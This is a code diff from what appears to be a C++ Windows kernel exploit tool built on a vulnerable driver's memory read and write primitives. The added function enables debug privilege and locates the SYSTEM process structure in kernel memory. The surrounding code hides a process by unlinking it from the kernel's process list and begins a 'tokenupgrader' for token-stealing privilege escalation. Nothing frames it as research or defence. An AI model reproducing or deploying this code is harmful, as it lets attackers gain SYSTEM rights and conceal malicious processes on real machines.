@@ -2,9 +2,44 @@
 
 //thx for reading my code ;)
 
+UINT64 admineprocess(VulnerableDriver& driver, const kerneloffsets& offsets) {
+    //code to get sedebug priv in current process
+    HANDLE hToken;
+    LUID luid;
+    TOKEN_PRIVILEGES tp;
+
+    OpenProcessToken(GetCurrentProcess(), TOKEN_ADJUST_PRIVILEGES, &hToken);
+    LookupPrivilegeValue(NULL, SE_DEBUG_NAME, &luid);
+
+    tp.PrivilegeCount = 1;
+    tp.Privileges[0].Luid = luid;
+    tp.Privileges[0].Attributes = SE_PRIVILEGE_ENABLED;
+
+    AdjustTokenPrivileges(hToken, FALSE, &tp, sizeof(tp), NULL, NULL);
+    CloseHandle(hToken);
+
+    //getting ntobase
+    UINT64 ntobase = 0;
+    LPVOID drivers[1024];
+    DWORD filler;
+    if (EnumDeviceDrivers(drivers, sizeof(drivers), &filler)) {
+        ntobase = reinterpret_cast<uint64_t>(drivers[0]);
+    }
+    else {
+        printf("need to run as admin.\n");
+    }
+    UINT64 ps_system_pointer = ntobase + offsets.PsInitialSystemProcess;
+    UINT64 result;
+
+    driver.Read(&result, ps_system_pointer, 0x8);
+    return result;
+}
+
+
 UINT64 getprocessbypid(VulnerableDriver& driver, UINT64 pid, const kerneloffsets& offsets)
 {
     UINT64 listEntry = driver.GetEPROCESS();
+
     UINT64 firstEntry = listEntry;
 
     while (true)
@@ -44,6 +79,8 @@ void hideprocessbypid(VulnerableDriver& driver, UINT64 pid, const kerneloffsets&
     driver.Write(forward + 0x8, backward);
     driver.Write(backward, forward);
 }
+
+
 
 
 void tokenupgrader(VulnerableDriver& driver, UINT64 pid, const kerneloffsets& offsets) {
